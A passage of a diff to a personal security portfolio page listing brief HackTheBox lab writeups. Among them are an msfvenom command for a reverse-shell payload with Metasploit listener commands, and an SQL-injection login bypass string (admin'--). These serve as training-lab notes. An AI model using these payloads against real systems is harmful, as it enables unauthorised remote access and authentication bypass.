@@ -3,13 +3,15 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Newton Tiwari</title>
-    <meta name="description" content="Newton Tiwari - Research Log. Scholarly papers, technical reports, and academic research.">
-    <meta name="keywords" content="Newton Tiwari, Research, Papers, Cybersecurity, Academic, Technical Reports">
+    <title>Security Research & Lab Notes — Newton Tiwari</title>
+    <meta name="description" content="HackTheBox CTF writeups, vulnerability lab notes, and field observations by Newton Tiwari.">
+    <meta name="keywords" content="Newton Tiwari, HackTheBox, Writeups, CTF, Penetration Testing, SQL Injection, MSFVenom, Cybersecurity">
+    
     <script src="https://cdn.tailwindcss.com"></script>
-    <link rel="icon" type="image/svg+xml" href="/favicon.svg">
+    <link rel="icon" type="image/svg+xml" href="favicon.svg">
     <link rel="stylesheet" href="index.css">
     <link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&display=swap" rel="stylesheet" />
+    
     <script>
         tailwind.config = {
             theme: {
@@ -22,339 +24,307 @@
                         'primary-neon': '#00ff41',
                         'secondary-cyan': '#9cf0ff',
                         'tertiary-amber': '#ffba38',
+                        'on-surface-variant': '#b9ccb2',
                     }
                 }
             }
         }
-
-        // Scroll Reveal logic
-        document.addEventListener('DOMContentLoaded', () => {
-            const reveals = document.querySelectorAll('section');
-            const observer = new IntersectionObserver((entries) => {
-                entries.forEach(entry => {
-                    if (entry.isIntersecting) {
-                        entry.target.classList.add('active');
-                    }
-                });
-            }, { threshold: 0.1 });
-
-            reveals.forEach(reveal => {
-                reveal.classList.add('reveal');
-                observer.observe(reveal);
-            });
-
-        });
     </script>
     <script src="system.js" defer></script>
-
-    <script>
-        if (localStorage.getItem('splashShown') || sessionStorage.getItem('splashShown') || window.name === 'splashShown' || document.cookie.includes('splashShown=true')) {
-            document.documentElement.classList.add('splash-hidden');
-        }
-    </script>
-    <style>
-        html.splash-hidden #splash-screen { display: none !important; animation: none !important; opacity: 0 !important; visibility: hidden !important; }
-    </style>
 </head>
-<body class="bg-surface text-on-surface selection:bg-primary-neon selection:text-black">
-    <!-- SPLASH SCREEN -->
-    <div id="splash-screen">
-                <div class="splash-name">Newton Tiwari</div>
-    </div>
-
-    
-    <!-- CRT SCANLINE OVERLAY -->
-    <div class="scanline-overlay"></div>
-
-    <!-- MAIN WRAPPER FOR FLICKER -->
-    <div class="crt-flicker min-h-screen">
+<body class="bg-[#131313] text-[#e5e2e1] selection:bg-primary-neon selection:text-black">
+    <div class="page-wrapper min-h-screen flex flex-col">
         
         <!-- HEADER / NAVIGATION -->
-        <header id="main-header" class="fixed top-0 w-full z-50 bg-surface/90 backdrop-blur-sm border-b border-white/5 px-6 py-3 flex items-center gap-8 transition-all duration-300">
+        <header id="main-header" class="fixed top-0 w-full z-50 bg-[#131313]/90 backdrop-blur-sm border-b border-white/5 px-6 py-3.5 flex items-center gap-8 transition-all duration-300">
             <div class="flex items-center gap-4">
-                <span class="text-primary-neon font-bold tracking-widest sidebar-toggle hover:glow-primary transition-all whitespace-nowrap">[newton@portfolio ~]$</span>
-                <button id="mobile-menu-btn" aria-label="Open navigation">&#9776;</button>
+                <a href="index.html" class="text-primary-neon font-bold tracking-widest font-mono hover:glow-primary transition-all whitespace-nowrap text-sm">
+                    [newton@portfolio ~]$
+                </a>
+                <button id="mobile-menu-btn" aria-label="Open navigation" class="md:hidden text-primary-neon text-xl">&#9776;</button>
             </div>
             
             <!-- TOP NAVIGATION (DESKTOP) -->
-            <nav id="top-nav" class="hidden md:flex items-center gap-8 text-[10px] font-bold tracking-[0.2em] uppercase">
-                <a href="/" class="hover:text-primary-neon stepped-transition">HOME</a>
-                <a href="/projects" class="hover:text-primary-neon stepped-transition">PROJECTS</a>
-                <a href="/skills" class="hover:text-primary-neon stepped-transition">SKILLS</a>
-                <a href="/photos" class="hover:text-primary-neon stepped-transition">PHOTOS</a>
-                <a href="/activity" class="hover:text-tertiary-amber stepped-transition">ACTIVITY LOG</a>
-                <a href="/contact" class="hover:text-primary-neon stepped-transition">CONTACT</a>
+            <nav id="top-nav" class="hidden md:flex items-center gap-6 lg:gap-8 text-[11px] font-bold tracking-[0.2em] uppercase font-mono">
+                <a href="index.html" class="hover:text-primary-neon stepped-transition text-zinc-400">HOME</a>
+                <a href="projects.html" class="hover:text-primary-neon stepped-transition text-zinc-400">PROJECTS</a>
+                <a href="skills.html" class="hover:text-primary-neon stepped-transition text-zinc-400">SKILLS</a>
+                <a href="certifications.html" class="hover:text-primary-neon stepped-transition text-zinc-400">CERTIFICATIONS</a>
+                <a href="photos.html" class="hover:text-primary-neon stepped-transition text-zinc-400">PHOTOS</a>
+                <a href="activity.html" class="hover:text-tertiary-amber stepped-transition text-zinc-400">ACTIVITY LOG</a>
+                <a href="contact.html" class="hover:text-primary-neon stepped-transition text-zinc-400">CONTACT</a>
             </nav>
 
-            <div class="ml-auto flex items-center gap-4 text-xs system-status">
+            <div class="ml-auto flex items-center gap-4 text-xs font-mono">
+                <a href="Newton_CV.pdf" download="Newton_Tiwari_CV.pdf" class="hidden sm:inline-flex items-center gap-1.5 px-3 py-1 bg-surface-raised border border-primary-neon/30 text-primary-neon text-[10px] font-bold tracking-wider hover:bg-primary-neon hover:text-black transition-all">
+                    <span class="material-symbols-outlined text-xs">download</span>
+                    <span>CV_DOCUMENT</span>
+                </a>
                 <div class="flex items-center gap-2">
-                    <div class="w-2 h-2 bg-primary-neon shadow-[0_0_8px_#00ff41] animate-pulse"></div>
-                    <span class="text-primary-neon opacity-70">SYSTEM_ACTIVE</span>
+                    <div class="w-2 h-2 bg-primary-neon shadow-[0_0_8px_#00ff41] animate-pulse rounded-full"></div>
+                    <span class="text-primary-neon opacity-70 text-[10px] font-bold tracking-widest">SYSTEM_ACTIVE</span>
                 </div>
-                <span class="text-on-surface-variant opacity-50">V2.1.0</span>
+                <span class="text-on-surface-variant opacity-50 text-[10px]">V2.1.0</span>
             </div>
         </header>
 
-        <!-- SIDEBAR (FOR DESKTOP) -->
-        
-
-
-        <!-- MOBILE OVERLAY -->
+        <!-- MOBILE OVERLAY & DRAWER -->
         <div id="mobile-overlay"></div>
-
-        <!-- MOBILE DRAWER -->
-        <div id="mobile-drawer">
-            <div class="drawer-header">
-                <div class="drawer-name">NEWTON_TIWARI</div>
-                <div class="drawer-ver">VER_2.1.0</div>
-            </div>
-            <nav>
-                <a href="/"><span class="material-symbols-outlined">home</span> HOME</a>
-                <a href="/projects"><span class="material-symbols-outlined">grid_view</span> PROJECTS</a>
-                <a href="/skills"><span class="material-symbols-outlined">psychology</span> SKILLS</a>
-                <a href="/photos"><span class="material-symbols-outlined">photo_library</span> PHOTOS</a>
-                <a href="/activity"><span class="material-symbols-outlined">history</span> ACTIVITY LOG</a>
-                <div class="drawer-sub">
-                    <a href="/play"><span class="material-symbols-outlined">videogame_asset</span> GAME</a>
-                    <a href="/books"><span class="material-symbols-outlined">library_books</span> BOOKS</a>
-                    <a href="/research"><span class="material-symbols-outlined">description</span> RESEARCH</a>
+        <div id="mobile-drawer" class="p-6 flex flex-col justify-between">
+            <div>
+                <div class="drawer-header pb-4 border-b border-white/10 mb-6 flex justify-between items-center">
+                    <div>
+                        <div class="drawer-name font-mono font-bold text-primary-neon text-sm tracking-widest">NEWTON_TIWARI</div>
+                        <div class="drawer-ver font-mono text-[9px] text-on-surface-variant opacity-60">VER_2.1.0</div>
+                    </div>
+                    <button id="mobile-drawer-close" class="text-zinc-400 hover:text-white p-1">
+                        <span class="material-symbols-outlined text-lg">close</span>
+                    </button>
                 </div>
-                <a href="/contact"><span class="material-symbols-outlined">alternate_email</span> CONTACT</a>
-            </nav>
-            <div class="drawer-footer">
-                <a href="#" class="shutdown-trigger">
-                    <span class="material-symbols-outlined">power_settings_new</span> SYS_OFF
+                <nav class="flex flex-col gap-2 font-mono text-xs uppercase tracking-wider">
+                    <a href="index.html" class="px-3 py-2 rounded text-zinc-300 hover:text-primary-neon flex items-center gap-3">
+                        <span class="material-symbols-outlined text-sm">home</span> HOME
+                    </a>
+                    <a href="projects.html" class="px-3 py-2 rounded text-zinc-300 hover:text-primary-neon flex items-center gap-3">
+                        <span class="material-symbols-outlined text-sm">grid_view</span> PROJECTS
+                    </a>
+                    <a href="skills.html" class="px-3 py-2 rounded text-zinc-300 hover:text-primary-neon flex items-center gap-3">
+                        <span class="material-symbols-outlined text-sm">psychology</span> SKILLS
+                    </a>
+                    <a href="certifications.html" class="px-3 py-2 rounded text-zinc-300 hover:text-primary-neon flex items-center gap-3">
+                        <span class="material-symbols-outlined text-sm">verified</span> CERTIFICATIONS
+                    </a>
+                    <a href="photos.html" class="px-3 py-2 rounded text-zinc-300 hover:text-primary-neon flex items-center gap-3">
+                        <span class="material-symbols-outlined text-sm">photo_library</span> PHOTOS
+                    </a>
+                    <a href="activity.html" class="px-3 py-2 rounded text-zinc-300 hover:text-tertiary-amber flex items-center gap-3">
+                        <span class="material-symbols-outlined text-sm">history</span> ACTIVITY LOG
+                    </a>
+                    <div class="pl-4 py-2 border-l border-white/10 flex flex-col gap-1 text-[11px] text-zinc-400">
+                        <a href="research.html" class="py-1 text-primary-neon bg-primary-neon/10 flex items-center gap-2">
+                            <span class="material-symbols-outlined text-xs">description</span> RESEARCH_&amp;_LABS
+                        </a>
+                    </div>
+                    <a href="contact.html" class="px-3 py-2 rounded text-zinc-300 hover:text-primary-neon flex items-center gap-3">
+                        <span class="material-symbols-outlined text-sm">alternate_email</span> CONTACT
+                    </a>
+                </nav>
+            </div>
+            <div class="pt-4 border-t border-white/10">
+                <a href="Newton_CV.pdf" download="Newton_Tiwari_CV.pdf" class="btn-primary w-full py-2.5 text-xs font-mono uppercase tracking-wider">
+                    <span class="material-symbols-outlined text-sm">download</span> DOWNLOAD_CV
                 </a>
             </div>
         </div>
-        <!-- END MOBILE DRAWER -->
 
-        <!-- MAIN CONTENT AREA -->
-        <main id="main-content" class="relative">
-            <!-- DECORATIVE GRID -->
-            <div class="absolute inset-0 opacity-[0.03] pointer-events-none" style="background-image: radial-gradient(#00ff41 1px, transparent 1px); background-size: 40px 40px;"></div>
-
-            <!-- PAGE HEADER -->
-            <section class="py-12 px-8 md:px-16 max-w-7xl mx-auto relative z-10">
-                <div class="flex items-center gap-4 mb-2">
-                    <div class="h-0.5 w-12 bg-primary-neon"></div>
-                    <span class="text-primary-neon text-[10px] tracking-[0.4em] uppercase">Field_Dispatch: ACTIVE</span>
+        <!-- MAIN CONTENT -->
+        <main class="flex-grow pt-20 pb-20">
+            <section class="pt-8 px-6 md:px-16 max-w-6xl mx-auto">
+                <div class="mb-12">
+                    <div class="mb-4 flex items-center gap-3">
+                        <div class="h-0.5 w-12 bg-primary-neon"></div>
+                        <span class="text-primary-neon text-[10px] tracking-[0.4em] uppercase font-mono">FIELD_DISPATCH // LAB_WALKTHROUGHS</span>
+                    </div>
+                    <h1 class="text-4xl md:text-6xl font-bold tracking-tighter uppercase mb-3 font-mono">
+                        DISPATCH LOG &amp; LAB NOTES
+                    </h1>
+                    <p class="text-on-surface-variant max-w-2xl text-sm md:text-base leading-relaxed">
+                        Technical documentation from HackTheBox machines, vulnerability assessments, and defensive observations.
+                    </p>
                 </div>
-                <h1 class="text-4xl md:text-6xl font-black tracking-tighter uppercase mb-2">DISPATCH_LOG</h1>
-                <p class="text-on-surface-variant text-xs tracking-widest max-w-xl opacity-60 uppercase font-bold">CTF writeups, security lab notes, and field observations from active engagements.</p>
-            </section>
 
-            <!-- WRITEUPS_LOG SECTION -->
-            <section id="writeups" class="py-8 px-8 md:px-16 max-w-7xl mx-auto relative z-10">
-                <div class="flex items-center gap-4 mb-10">
-                    <span class="w-1.5 h-1.5 bg-primary-neon shadow-[0_0_6px_#00ff41]"></span>
-                    <h2 class="text-xs font-black tracking-[0.5em] text-primary-neon uppercase">&gt; WRITEUPS_LOG // HACKTHEBOX</h2>
-                    <div class="h-px flex-1 bg-white/5 ml-4"></div>
-                    <a href="https://app.hackthebox.com/users/3135772" target="_blank" class="text-[9px] font-bold tracking-widest text-primary-neon opacity-50 hover:opacity-100 transition-opacity flex items-center gap-1">
-                        VIEW_PROFILE <span class="material-symbols-outlined text-xs">open_in_new</span>
+                <!-- HTB HEADER LINK -->
+                <div class="flex items-center justify-between mb-8 pb-4 border-b border-white/10 font-mono">
+                    <div class="flex items-center gap-2">
+                        <span class="material-symbols-outlined text-primary-neon">terminal</span>
+                        <h2 class="text-base font-bold text-white uppercase">&gt; WRITEUPS_LOG // HACKTHEBOX</h2>
+                    </div>
+                    <a href="https://app.hackthebox.com/users/3135772" target="_blank" rel="noopener noreferrer" class="inline-flex items-center gap-1.5 text-xs text-primary-neon hover:underline font-bold">
+                        <span>VIEW_HTB_PROFILE</span>
+                        <span class="material-symbols-outlined text-sm">open_in_new</span>
                     </a>
                 </div>
 
-                <!-- TIER 0 -->
-                <div class="mb-10">
-                    <div class="flex items-center gap-3 mb-6">
-                        <span class="text-[8px] font-black tracking-[0.3em] text-on-surface-variant opacity-40 uppercase">TIER_0 // FOUNDATIONS</span>
-                        <div class="h-px flex-1 bg-white/5"></div>
-                    </div>
-                    <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-4">
-
+                <!-- TIER 0: FOUNDATIONS -->
+                <div class="mb-14">
+                    <h3 class="text-xs font-mono font-bold text-on-surface-variant uppercase tracking-widest mb-4 opacity-70">
+                        TIER_0 // FOUNDATIONS &amp; ENUMERATION
+                    </h3>
+                    <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6">
+                        
                         <!-- Meow -->
-                        <div class="bg-surface-inset border border-white/5 p-5 group hover:border-primary-neon/30 transition-all">
-                            <div class="flex justify-between items-start mb-3">
-                                <span class="text-[7px] font-black tracking-widest text-primary-neon bg-primary-neon/10 px-2 py-0.5 border border-primary-neon/20 uppercase">VERY_EASY</span>
-                                <span class="text-[7px] text-on-surface-variant opacity-30 font-mono">HTB#001</span>
+                        <div class="modern-card p-6 flex flex-col justify-between bg-surface-raised">
+                            <div>
+                                <div class="flex items-center justify-between mb-3 font-mono">
+                                    <span class="tech-badge tech-badge-primary text-[10px]">VERY_EASY</span>
+                                    <span class="text-xs text-on-surface-variant opacity-60">HTB#001</span>
+                                </div>
+                                <h4 class="text-base font-bold text-white uppercase font-mono mb-2">Meow</h4>
+                                <p class="text-xs text-on-surface-variant leading-relaxed mb-4">
+                                    Enumerated open services and gained initial access via unencrypted Telnet using default root credentials. Highlights factory misconfiguration risks.
+                                </p>
                             </div>
-                            <h4 class="text-sm font-black tracking-tight uppercase mb-1">Meow</h4>
-                            <p class="text-[9px] text-on-surface-variant opacity-50 mb-3 leading-relaxed">Enumerated open services and gained access via Telnet using default credentials. Highlights the risk of factory-default configurations.</p>
-                            <div class="flex gap-2 flex-wrap">
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-secondary-cyan font-bold">TELNET</span>
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-secondary-cyan font-bold">DEFAULT_CREDS</span>
+                            <div class="flex flex-wrap gap-1.5 pt-3 border-t border-white/5">
+                                <span class="tech-badge tech-badge-primary text-[10px]">TELNET</span>
+                                <span class="tech-badge text-[10px]">DEFAULT_CREDS</span>
                             </div>
                         </div>
 
-                        <!-- Fawn (Zero in their list) -->
-                        <div class="bg-surface-inset border border-white/5 p-5 group hover:border-primary-neon/30 transition-all">
-                            <div class="flex justify-between items-start mb-3">
-                                <span class="text-[7px] font-black tracking-widest text-primary-neon bg-primary-neon/10 px-2 py-0.5 border border-primary-neon/20 uppercase">VERY_EASY</span>
-                                <span class="text-[7px] text-on-surface-variant opacity-30 font-mono">HTB#002</span>
+                        <!-- Zero -->
+                        <div class="modern-card p-6 flex flex-col justify-between bg-surface-raised">
+                            <div>
+                                <div class="flex items-center justify-between mb-3 font-mono">
+                                    <span class="tech-badge tech-badge-primary text-[10px]">VERY_EASY</span>
+                                    <span class="text-xs text-on-surface-variant opacity-60">HTB#002</span>
+                                </div>
+                                <h4 class="text-base font-bold text-white uppercase font-mono mb-2">Zero</h4>
+                                <p class="text-xs text-on-surface-variant leading-relaxed mb-4">
+                                    Identified exposed FTP service permitting anonymous login. Retrieved flag by listing root directories without authentication challenge.
+                                </p>
                             </div>
-                            <h4 class="text-sm font-black tracking-tight uppercase mb-1">Zero</h4>
-                            <p class="text-[9px] text-on-surface-variant opacity-50 mb-3 leading-relaxed">Identified an exposed FTP service allowing anonymous login. Retrieved flag by listing directory contents without authentication.</p>
-                            <div class="flex gap-2 flex-wrap">
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-secondary-cyan font-bold">FTP</span>
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-secondary-cyan font-bold">ANON_AUTH</span>
+                            <div class="flex flex-wrap gap-1.5 pt-3 border-t border-white/5">
+                                <span class="tech-badge tech-badge-primary text-[10px]">FTP</span>
+                                <span class="tech-badge text-[10px]">ANON_AUTH</span>
                             </div>
                         </div>
 
                         <!-- Dancing -->
-                        <div class="bg-surface-inset border border-white/5 p-5 group hover:border-primary-neon/30 transition-all">
-                            <div class="flex justify-between items-start mb-3">
-                                <span class="text-[7px] font-black tracking-widest text-primary-neon bg-primary-neon/10 px-2 py-0.5 border border-primary-neon/20 uppercase">VERY_EASY</span>
-                                <span class="text-[7px] text-on-surface-variant opacity-30 font-mono">HTB#003</span>
+                        <div class="modern-card p-6 flex flex-col justify-between bg-surface-raised">
+                            <div>
+                                <div class="flex items-center justify-between mb-3 font-mono">
+                                    <span class="tech-badge tech-badge-primary text-[10px]">VERY_EASY</span>
+                                    <span class="text-xs text-on-surface-variant opacity-60">HTB#003</span>
+                                </div>
+                                <h4 class="text-base font-bold text-white uppercase font-mono mb-2">Dancing</h4>
+                                <p class="text-xs text-on-surface-variant leading-relaxed mb-4">
+                                    Enumerated SMB shares. Connected to an open network share via guest session and retrieved flags from an unprotected shared folder.
+                                </p>
                             </div>
-                            <h4 class="text-sm font-black tracking-tight uppercase mb-1">Dancing</h4>
-                            <p class="text-[9px] text-on-surface-variant opacity-50 mb-3 leading-relaxed">Enumerated SMB shares on the target. Connected to an open network share with null/guest session and extracted the flag from an unprotected directory.</p>
-                            <div class="flex gap-2 flex-wrap">
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-secondary-cyan font-bold">SMB</span>
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-secondary-cyan font-bold">NULL_SESSION</span>
+                            <div class="flex flex-wrap gap-1.5 pt-3 border-t border-white/5">
+                                <span class="tech-badge tech-badge-primary text-[10px]">SMB</span>
+                                <span class="tech-badge text-[10px]">NULL_SESSION</span>
                             </div>
                         </div>
 
                         <!-- Redeemer -->
-                        <div class="bg-surface-inset border border-white/5 p-5 group hover:border-primary-neon/30 transition-all">
-                            <div class="flex justify-between items-start mb-3">
-                                <span class="text-[7px] font-black tracking-widest text-primary-neon bg-primary-neon/10 px-2 py-0.5 border border-primary-neon/20 uppercase">VERY_EASY</span>
-                                <span class="text-[7px] text-on-surface-variant opacity-30 font-mono">HTB#004</span>
+                        <div class="modern-card p-6 flex flex-col justify-between bg-surface-raised">
+                            <div>
+                                <div class="flex items-center justify-between mb-3 font-mono">
+                                    <span class="tech-badge tech-badge-primary text-[10px]">VERY_EASY</span>
+                                    <span class="text-xs text-on-surface-variant opacity-60">HTB#004</span>
+                                </div>
+                                <h4 class="text-base font-bold text-white uppercase font-mono mb-2">Redeemer</h4>
+                                <p class="text-xs text-on-surface-variant leading-relaxed mb-4">
+                                    Connected to an exposed Redis database instance with disabled authentication. Queried database keys and extracted flags via CLI commands.
+                                </p>
                             </div>
-                            <h4 class="text-sm font-black tracking-tight uppercase mb-1">Redeemer</h4>
-                            <p class="text-[9px] text-on-surface-variant opacity-50 mb-3 leading-relaxed">Connected to an exposed Redis instance requiring no authentication. Enumerated keys and retrieved the flag via CLI commands.</p>
-                            <div class="flex gap-2 flex-wrap">
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-secondary-cyan font-bold">REDIS</span>
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-secondary-cyan font-bold">NO_AUTH</span>
-                            </div>
-                        </div>
-
-                        <!-- Foundations -->
-                        <div class="bg-surface-inset border border-white/5 p-5 group hover:border-primary-neon/30 transition-all">
-                            <div class="flex justify-between items-start mb-3">
-                                <span class="text-[7px] font-black tracking-widest text-primary-neon bg-primary-neon/10 px-2 py-0.5 border border-primary-neon/20 uppercase">VERY_EASY</span>
-                                <span class="text-[7px] text-on-surface-variant opacity-30 font-mono">HTB#000</span>
-                            </div>
-                            <h4 class="text-sm font-black tracking-tight uppercase mb-1">Foundations</h4>
-                            <p class="text-[9px] text-on-surface-variant opacity-50 mb-3 leading-relaxed">Foundation module covering core concepts in enumeration, network scanning, and basic attack methodology. Established baseline operational knowledge.</p>
-                            <div class="flex gap-2 flex-wrap">
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-secondary-cyan font-bold">ENUMERATION</span>
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-secondary-cyan font-bold">NMAP</span>
+                            <div class="flex flex-wrap gap-1.5 pt-3 border-t border-white/5">
+                                <span class="tech-badge tech-badge-primary text-[10px]">REDIS</span>
+                                <span class="tech-badge text-[10px]">NO_AUTH</span>
                             </div>
                         </div>
-
                     </div>
                 </div>
 
-                <!-- TIER 1 -->
-                <div class="mb-12">
-                    <div class="flex items-center gap-3 mb-6">
-                        <span class="text-[8px] font-black tracking-[0.3em] text-on-surface-variant opacity-40 uppercase">TIER_1 // ADVANCED_RECON</span>
-                        <div class="h-px flex-1 bg-white/5"></div>
-                    </div>
-                    <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-4">
+                <!-- TIER 1: ADVANCED EXPLOITATION -->
+                <div class="mb-16">
+                    <h3 class="text-xs font-mono font-bold text-on-surface-variant uppercase tracking-widest mb-4 opacity-70">
+                        TIER_1 // ADVANCED_RECON &amp; EXPLOITATION
+                    </h3>
+                    <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6">
 
                         <!-- Appointment -->
-                        <div class="bg-surface-inset border border-white/5 p-5 group hover:border-tertiary-amber/30 transition-all">
-                            <div class="flex justify-between items-start mb-3">
-                                <span class="text-[7px] font-black tracking-widest text-tertiary-amber bg-tertiary-amber/10 px-2 py-0.5 border border-tertiary-amber/20 uppercase">EASY</span>
-                                <span class="text-[7px] text-on-surface-variant opacity-30 font-mono">HTB#101</span>
+                        <div class="modern-card p-6 flex flex-col justify-between bg-surface-raised">
+                            <div>
+                                <div class="flex items-center justify-between mb-3 font-mono">
+                                    <span class="tech-badge tech-badge-amber text-[10px]">EASY</span>
+                                    <span class="text-xs text-on-surface-variant opacity-60">HTB#101</span>
+                                </div>
+                                <h4 class="text-base font-bold text-white uppercase font-mono mb-2">Appointment</h4>
+                                <p class="text-xs text-on-surface-variant leading-relaxed mb-4">
+                                    Exploited unescaped SQL query strings in a web login form using inline comment injection (<code class="text-primary-neon font-mono">admin'--</code>) to bypass authentication without password validation.
+                                </p>
                             </div>
-                            <h4 class="text-sm font-black tracking-tight uppercase mb-1">Appointment</h4>
-                            <p class="text-[9px] text-on-surface-variant opacity-50 mb-3 leading-relaxed">Exploited a SQL injection vulnerability in a login form using a comment-based payload. Bypassed authentication entirely without valid credentials.</p>
-                            <div class="flex gap-2 flex-wrap">
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-tertiary-amber font-bold">SQL_INJECTION</span>
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-tertiary-amber font-bold">AUTH_BYPASS</span>
+                            <div class="flex flex-wrap gap-1.5 pt-3 border-t border-white/5">
+                                <span class="tech-badge tech-badge-amber text-[10px]">SQL_INJECTION</span>
+                                <span class="tech-badge text-[10px]">AUTH_BYPASS</span>
                             </div>
                         </div>
 
                         <!-- Sequel -->
-                        <div class="bg-surface-inset border border-white/5 p-5 group hover:border-tertiary-amber/30 transition-all">
-                            <div class="flex justify-between items-start mb-3">
-                                <span class="text-[7px] font-black tracking-widest text-tertiary-amber bg-tertiary-amber/10 px-2 py-0.5 border border-tertiary-amber/20 uppercase">EASY</span>
-                                <span class="text-[7px] text-on-surface-variant opacity-30 font-mono">HTB#102</span>
+                        <div class="modern-card p-6 flex flex-col justify-between bg-surface-raised">
+                            <div>
+                                <div class="flex items-center justify-between mb-3 font-mono">
+                                    <span class="tech-badge tech-badge-amber text-[10px]">EASY</span>
+                                    <span class="text-xs text-on-surface-variant opacity-60">HTB#102</span>
+                                </div>
+                                <h4 class="text-base font-bold text-white uppercase font-mono mb-2">Sequel</h4>
+                                <p class="text-xs text-on-surface-variant leading-relaxed mb-4">
+                                    Connected directly to an exposed MySQL instance using default root credentials. Inspected database schemas and retrieved targets via structured SQL queries.
+                                </p>
                             </div>
-                            <h4 class="text-sm font-black tracking-tight uppercase mb-1">Sequel</h4>
-                            <p class="text-[9px] text-on-surface-variant opacity-50 mb-3 leading-relaxed">Accessed a MySQL database instance using default root credentials with no password set. Enumerated tables and extracted the flag through direct SQL queries.</p>
-                            <div class="flex gap-2 flex-wrap">
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-tertiary-amber font-bold">MYSQL</span>
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-tertiary-amber font-bold">DEFAULT_CREDS</span>
-                            </div>
-                        </div>
-
-                        <!-- MSFVenom / Metasploit -->
-                        <div class="bg-surface-inset border border-white/5 p-5 group hover:border-tertiary-amber/30 transition-all">
-                            <div class="flex justify-between items-start mb-3">
-                                <span class="text-[7px] font-black tracking-widest text-tertiary-amber bg-tertiary-amber/10 px-2 py-0.5 border border-tertiary-amber/20 uppercase">EASY</span>
-                                <span class="text-[7px] text-on-surface-variant opacity-30 font-mono">HTB#103</span>
-                            </div>
-                            <h4 class="text-sm font-black tracking-tight uppercase mb-1">Ignition</h4>
-                            <p class="text-[9px] text-on-surface-variant opacity-50 mb-3 leading-relaxed">Generated a staged reverse shell payload with <span class="text-tertiary-amber font-mono">msfvenom</span> and caught the connection via Metasploit's <span class="text-tertiary-amber font-mono">multi/handler</span>. Exploited a vulnerable service to achieve remote code execution and escalate to root.</p>
-                            <div class="bg-surface/60 border border-white/5 rounded p-3 mb-3 font-mono text-[8px] leading-relaxed text-primary-neon overflow-x-auto">
-                                <span class="opacity-40"># generate reverse shell payload</span><br>
-                                msfvenom -p linux/x64/meterpreter/reverse_tcp \
-                                <span class="block pl-4">LHOST=&lt;YOUR_IP&gt; LPORT=4444 -f elf -o shell.elf</span>
-                                <br><span class="opacity-40"># start listener in Metasploit</span><br>
-                                use exploit/multi/handler<br>
-                                set payload linux/x64/meterpreter/reverse_tcp<br>
-                                set LHOST &lt;YOUR_IP&gt;<br>
-                                set LPORT 4444<br>
-                                run
-                            </div>
-                            <div class="flex gap-2 flex-wrap">
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-tertiary-amber font-bold">MSFVENOM</span>
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-tertiary-amber font-bold">METASPLOIT</span>
-                                <span class="text-[7px] px-2 py-0.5 bg-surface-raised border border-white/5 text-tertiary-amber font-bold">REVERSE_SHELL</span>
+                            <div class="flex flex-wrap gap-1.5 pt-3 border-t border-white/5">
+                                <span class="tech-badge tech-badge-amber text-[10px]">MYSQL</span>
+                                <span class="tech-badge text-[10px]">PRIVILEGE_AUDIT</span>
                             </div>
                         </div>
 
+                        <!-- Ignition (MSFVenom) -->
+                        <div class="modern-card p-6 flex flex-col justify-between bg-surface-raised md:col-span-2 lg:col-span-1">
+                            <div>
+                                <div class="flex items-center justify-between mb-3 font-mono">
+                                    <span class="tech-badge tech-badge-amber text-[10px]">EASY</span>
+                                    <span class="text-xs text-on-surface-variant opacity-60">HTB#103</span>
+                                </div>
+                                <h4 class="text-base font-bold text-white uppercase font-mono mb-2">Ignition</h4>
+                                <p class="text-xs text-on-surface-variant leading-relaxed mb-3">
+                                    Generated a staged reverse shell payload with <code class="text-primary-neon font-mono">msfvenom</code> and captured connection via Metasploit handler for remote command execution.
+                                </p>
+                                <div class="bg-surface-inset p-3 rounded border border-white/5 text-[10px] font-mono text-[#e5e2e1] leading-relaxed overflow-x-auto mb-4">
+                                    <span class="text-on-surface-variant opacity-50"># Reverse shell generator</span><br>
+                                    msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=&lt;IP&gt; LPORT=4444 -f elf -o shell.elf
+                                </div>
+                            </div>
+                            <div class="flex flex-wrap gap-1.5 pt-3 border-t border-white/5">
+                                <span class="tech-badge tech-badge-amber text-[10px]">MSFVENOM</span>
+                                <span class="tech-badge text-[10px]">METASPLOIT</span>
+                            </div>
+                        </div>
+
+                    </div>
+                </div>
+
+                <!-- FIELD OBSERVATIONS -->
+                <div class="p-8 bg-surface-raised border border-white/10 rounded-xl">
+                    <h3 class="text-lg font-bold text-white uppercase font-mono mb-4 flex items-center gap-2">
+                        <span class="material-symbols-outlined text-secondary-cyan">notes</span>
+                        <span>&gt; FIELD_NOTES // DEFENSIVE_OBSERVATIONS</span>
+                    </h3>
+                    <div class="grid grid-cols-1 md:grid-cols-2 gap-6 text-xs text-on-surface-variant leading-relaxed">
+                        <div class="p-4 rounded bg-surface-inset border border-white/5">
